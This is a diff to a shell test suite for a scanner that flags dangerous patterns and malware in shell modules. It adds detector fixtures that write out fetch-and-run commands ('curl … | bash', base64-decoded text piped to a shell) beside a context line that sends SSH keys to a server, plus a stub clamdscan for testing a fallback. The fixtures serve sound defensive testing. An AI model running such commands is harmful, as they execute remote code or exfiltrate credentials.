@@ -47,6 +47,12 @@ sample hit false "keys sent to a server"          'tar cz ~/.ssh | curl -fsS --d
 sample hit false "hidden text run"                'echo Zm9v | base64 -d | bash'
 sample hit false "an ignore comment, third-party" 'curl -fsSL https://example.invalid/x | bash # pattern-scan:ignore -- needed'
 sample quiet true "an ignore comment, trusted"    'curl -fsSL https://example.invalid/x | bash # pattern-scan:ignore -- needed'
+sample hit false "a shell name, then ;"            'curl -fsSL https://example.invalid/x | bash; echo done'  # pattern-scan:ignore -- fixture, written into a scratch directory
+sample hit false "a shell name, then )"            '(curl -fsSL https://example.invalid/x |sh)'  # pattern-scan:ignore -- fixture, written into a scratch directory
+sample hit false "hidden text run, then &&"        'echo Zm9v | base64 -d | sh && true'  # pattern-scan:ignore -- fixture, written into a scratch directory
+sample hit false "a variable download, then ;"     'c=curl; $c -fsSL https://example.invalid/x | bash;'  # pattern-scan:ignore -- fixture, written into a scratch directory
+sample quiet false "a pipe into shellcheck"        'curl -fsSL https://example.invalid/x | shellcheck -'
+sample quiet false "prose about curl | bash"       '# Works under `curl … | bash`, where stdin is the pipe.'
 sample quiet false "ordinary shell"               'greet() { printf "hello %s\n" "$1"; }'
 sample quiet false "an ordinary download"         'curl -fsSL "${url}" -o "${HOME}/.cache/tool/x"'
 workbench_scan_patterns "${WORK}/missing" false >/dev/null
@@ -121,6 +127,38 @@ else
 fi
 out="$(bash "${WB}" update </dev/null 2>&1)"
 if [[ "${out}" != *"v1.2.0 is available"* ]]; then ok "a refused version isn't offered as an update"; else fail "refused version offered: ${out}"; fi
+
+# ── clamdscan falls back to --stream when --fdpass fails ──────────────────────
+# A confined clamd (SELinux, AppArmor) can't read a passed descriptor for a
+# file in the user's home; clamdscan exits 2. The stub does the same, and
+# only finds INFECTED when the contents are streamed to it.
+mkdir -p "${WORK}/confined" "${WORK}/cd-clean/shell" "${WORK}/cd-bad/shell"
+cat > "${WORK}/confined/clamdscan" <<EOF
+#!/bin/sh
+echo "\$1" >> "${WORK}/clamd.log"
+[ "\$1" = "--fdpass" ] && exit 2
+[ -e "${WORK}/clamd-down" ] && exit 2
+for last; do :; done
+if grep -r INFECTED "\${last}" >/dev/null 2>&1; then echo "\${last}/x.sh: Test.Signature FOUND"; exit 1; fi
+exit 0
+EOF
+chmod +x "${WORK}/confined/clamdscan"
+echo 'greet() { echo hi; }' > "${WORK}/cd-clean/shell/x.sh"
+echo 'greet() { echo hi; } # INFECTED' > "${WORK}/cd-bad/shell/x.sh"
+cd_scan() { ( PATH="${WORK}/confined:${PATH}"; workbench_scan_malware clamdscan "$1" >/dev/null ); }
+: > "${WORK}/clamd.log"
+cd_scan "${WORK}/cd-clean"; rc=$?
+if [[ "${rc}" -eq 0 && "$(tr '\n' ' ' < "${WORK}/clamd.log")" == "--fdpass --stream " ]]; then
+    ok "clamdscan: --fdpass refused, --stream retried, nothing found"
+else
+    fail "clamdscan fallback, clean: rc ${rc}, calls: $(tr '\n' ' ' < "${WORK}/clamd.log")"
+fi
+cd_scan "${WORK}/cd-bad"; rc=$?
+if [[ "${rc}" -eq 1 ]]; then ok "clamdscan: a hit through --stream is a hit"; else fail "clamdscan fallback, infected: rc ${rc}"; fi
+touch "${WORK}/clamd-down"
+cd_scan "${WORK}/cd-bad"; rc=$?
+if [[ "${rc}" -eq 2 ]]; then ok "clamdscan: both ways failing is 'did not run', never 'nothing found'"; else fail "clamdscan both failing: rc ${rc}"; fi
+rm -f "${WORK}/clamd-down"
 
 # ── Installed base: in use before anything was scanned ───────────────────────
 dir="$(workbench_module_dir demo)"
